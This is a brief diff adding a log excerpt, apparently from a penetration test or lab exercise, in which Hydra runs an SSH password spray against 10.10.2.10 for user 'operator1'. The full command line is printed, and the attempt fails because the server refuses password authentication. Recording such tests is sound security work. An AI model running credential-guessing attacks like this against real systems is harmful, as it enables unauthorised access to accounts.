@@ -1,0 +1,8 @@
+[S2] hydra password spray at 10.10.2.10:22 ...
+  
+  Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-08 14:27:24
+  [DATA] max 4 tasks per 1 server, overall 4 tasks, 5 login tries (l:1/p:5), ~2 tries per task
+  [DATA] attacking ssh://10.10.2.10:22/
+  [ERROR] target ssh://10.10.2.10:22/ does not support password authentication (method reply 4).
+  # Hydra v9.4 run at 2026-12-08 14:27:24 on 10.10.2.10 ssh (hydra -l operator1 -P /tmp/pw.txt -t4 -f -o /tmp/h.out ssh://10.10.2.10)
+[S2] BLOCKED: password auth refused for every attempt (PasswordAuthentication no)
